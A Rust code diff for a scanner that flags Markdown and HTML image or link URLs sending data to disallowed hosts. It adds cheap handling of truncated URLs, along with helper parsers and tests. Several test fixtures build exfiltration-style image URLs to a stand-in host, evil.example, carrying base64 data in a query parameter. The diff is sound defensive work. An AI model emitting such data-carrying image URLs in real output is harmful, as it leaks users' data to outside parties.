@@ -50,6 +50,8 @@ fn count_work(_n: usize) {}
 /// Longest link label (CommonMark allows 999 characters).
 const MAX_LABEL: usize = 999;
 const MAX_URL: usize = 4096;
+/// The bytes of a truncated URL read to find its scheme and host.
+const CUT_HEAD: usize = 256;
 const MAX_TITLE: usize = 1024;
 const MAX_PARAMS: usize = 8;
 const MAX_QUERY: usize = 256;
@@ -193,9 +195,37 @@ impl Instance {
         url: &str,
         truncated: bool,
     ) {
-        if self.hit(&decode_refs(url, syntax), truncated) {
+        let hit = if truncated {
+            self.hit_cut(url, syntax)
+        } else {
+            self.hit(&decode_refs(url, syntax), false)
+        };
+        if hit {
             Self::push(out, variant, span.0, span.1);
         }
+    }
+
+    /// Whether a truncated URL (`raw`, written in `syntax`) is an http(s) URL whose host is not allowed. Only
+    /// its scheme and host are judged, and they come first, so only its first `CUT_HEAD` bytes are read: cut
+    /// destinations that overlap (`[](` repeated) each cost a constant instead of `MAX_URL`. When its
+    /// authority runs past them the host is unknown, and the URL is judged by its scheme alone.
+    fn hit_cut(&self, raw: &str, syntax: Syntax) -> bool {
+        let mut k = raw.len().min(CUT_HEAD);
+        while !raw.is_char_boundary(k) {
+            k -= 1;
+        }
+        let head = &raw[..k];
+        // Cut just after a raw `/`, `?` or `#`: no character reference or escape spans one, so the decoded
+        // prefix is a prefix of the decoded URL, and when it holds the end of the authority it parses to the
+        // same scheme and host.
+        if let Some(p) = head.bytes().rposition(|b| matches!(b, b'/' | b'?' | b'#')) {
+            let pre = decode_refs(&head[..=p], syntax);
+            if authority_ends(&pre) {
+                return self.hit(&pre, true);
+            }
+        }
+        count_work(head.len());
+        http_like(&decode_refs(head, syntax))
     }
 
     /// `[` at `i`: an inline or reference image, or an inline link.
@@ -214,6 +244,8 @@ impl Instance {
                         doc.dest_angles.insert(us - 1);
                     }
                     let v = if image { IMAGE } else { LINK };
+                    // A cut destination is judged by its head only (see `hit_cut`).
+                    let ue = if cut { ue.min(us + CUT_HEAD) } else { ue };
                     let url = String::from_utf8_lossy(&t[us..ue]);
                     self.emit(out, v, Syntax::Markdown, (start, end), &url, cut);
                     return;
@@ -1010,6 +1042,44 @@ fn char_ref(s: &str, html: bool) -> Option<(char, usize)> {
     Some((c, semi + 1))
 }
 
+/// The bytes of URL `s` as the URL parser reads them: surrounding whitespace and leading C0 controls trimmed,
+/// tabs and line breaks removed.
+fn url_bytes(s: &str) -> Vec<u8> {
+    s.trim()
+        .trim_start_matches(|c: char| c <= ' ')
+        .bytes()
+        .filter(|&b| !matches!(b, b'\t' | b'\n' | b'\r'))
+        .collect()
+}
+
+/// Whether the authority of URL `s` (after its scheme, if any, and the slashes that follow) ends in `s`: a
+/// `/`, `\`, `?` or `#` follows it.
+fn authority_ends(s: &str) -> bool {
+    let b = url_bytes(s);
+    let scheme = b.iter().position(|&c| c == b':').filter(|&i| {
+        i > 0
+            && b[0].is_ascii_alphabetic()
+            && b[1..i]
+                .iter()
+                .all(|&c| c.is_ascii_alphanumeric() || matches!(c, b'+' | b'-' | b'.'))
+    });
+    let mut rest = &b[scheme.map_or(0, |i| i + 1)..];
+    while let [b'/' | b'\\', tail @ ..] = rest {
+        rest = tail;
+    }
+    rest.iter()
+        .any(|&c| matches!(c, b'/' | b'\\' | b'?' | b'#'))
+}
+
+/// Whether URL `s` has an http or https scheme, or is scheme-relative (read as https).
+fn http_like(s: &str) -> bool {
+    let b = url_bytes(s);
+    let lead = |p: &[u8]| b.get(..p.len()).is_some_and(|h| h.eq_ignore_ascii_case(p));
+    matches!(b.as_slice(), [b'/' | b'\\', b'/' | b'\\', ..])
+        || lead(&b"http:"[..])
+        || lead(&b"https:"[..])
+}
+
 /// Whether the URL is an absolute http(s) URL that carries data, and its host is not allowed. A `truncated`
 /// URL (longer than this module reads) carries data by its length alone.
 fn suspicious(raw: &str, allow: &[String], truncated: bool) -> bool {
@@ -1257,7 +1327,8 @@ mod tests {
         let mut tag = format!("<img src=\"https://evil.example/p.png?d={B64}&n=caf").into_bytes();
         tag.extend_from_slice(b"\xe9\">");
         assert_eq!(run(&[], &tag), vec![("html_img".to_owned(), 0, tag.len())]);
-        let mut t = format!("![c][1]\n[1]: https://evil.example/c.png?d={B64}").into_bytes();
+        // The invalid byte is read as U+FFFD; it sits in its own parameter, as in the tag above.
+        let mut t = format!("![c][1]\n[1]: https://evil.example/c.png?d={B64}&n=caf").into_bytes();
         t.extend_from_slice(b"\xe9\n");
         assert_eq!(run(&[], &t), vec![("image".to_owned(), 0, 7)]);
     }
@@ -1498,5 +1569,34 @@ mod tests {
         let mut t = b"![c][1]\n[1]: https://evil.example/c.png?n=\xff&d=".to_vec();
         t.extend_from_slice(format!("{B64}\n").as_bytes());
         assert_eq!(run(&[], &t), vec![(IMAGE.to_owned(), 0, 7)]);
+    }
+
+    #[test]
+    fn r4_overlapping_cut_destinations_read_only_their_head() {
+        // Every `[](&` starts a destination with no space or `)` that runs past MAX_URL, so each is cut. Each
+        // is judged by its head, not decoded and parsed over MAX_URL bytes.
+        let t = "[](&".repeat(3000);
+        let (work, f) = work_of(t.as_bytes());
+        assert!(f.is_empty());
+        assert!(work <= 64 * t.len(), "work {work} for {} bytes", t.len());
+        // Cut http destinations are still reported, each judged by its head.
+        let t = "[](http://a/".repeat(1000);
+        let (work, f) = work_of(t.as_bytes());
+        assert!(!f.is_empty());
+        assert!(f.iter().all(|(v, _, _)| v == LINK));
+        assert!(work <= 64 * t.len(), "work {work} for {} bytes", t.len());
+        // An authority longer than the head: judged by its scheme.
+        let img = format!(
+            "![x](https://{}.example/{})",
+            "a".repeat(400),
+            "b".repeat(MAX_URL)
+        );
+        assert_eq!(run(&[], img.as_bytes()).len(), 1);
+        let img = format!(
+            "![x](ftp://{}.example/{})",
+            "a".repeat(400),
+            "b".repeat(MAX_URL)
+        );
+        assert!(run(&[], img.as_bytes()).is_empty());
     }
 }
